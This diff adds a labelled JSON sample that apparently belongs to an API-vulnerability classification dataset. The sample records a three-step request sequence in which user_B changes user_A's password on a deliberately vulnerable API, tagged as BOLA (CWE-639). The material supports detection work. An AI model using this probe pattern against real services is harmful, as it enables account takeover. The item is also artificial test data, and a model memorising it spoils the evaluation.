@@ -1,0 +1,33 @@
+{
+  "id": "api1_pos_01",
+  "split": "fewshot",
+  "type": "positive",
+  "target_category": "API1:2023-BOLA",
+  "variant": "modify_other_users_password",
+  "origin": "vampi/capture",
+  "evidence_level": "confirmed",
+  "input": {
+    "request_sequence": [
+      {
+        "step": "baseline",
+        "request": "POST /users/v1/login",
+        "body": {"username": "user_A", "password": "<NEW_PASSWORD>"},
+        "response_excerpt": {"status": "fail"}
+      },
+      {
+        "step": "probe",
+        "request": "PUT /users/v1/user_A/password (auth as user_B)",
+        "body": {"password": "<NEW_PASSWORD>"},
+        "response_excerpt": {"status": "success"}
+      },
+      {
+        "step": "verify",
+        "request": "POST /users/v1/login",
+        "body": {"username": "user_A", "password": "<NEW_PASSWORD>"},
+        "response_excerpt": {"status": "success"}
+      }
+    ]
+  },
+  "rationale": "A request authenticated as user_B changed user_A's password, and user_A could then log in with the new password, so the endpoint does not tie the path user to the caller.",
+  "label": {"vulnerable": true, "category": "API1:2023-BOLA", "cwe_id": "CWE-639"}
+}
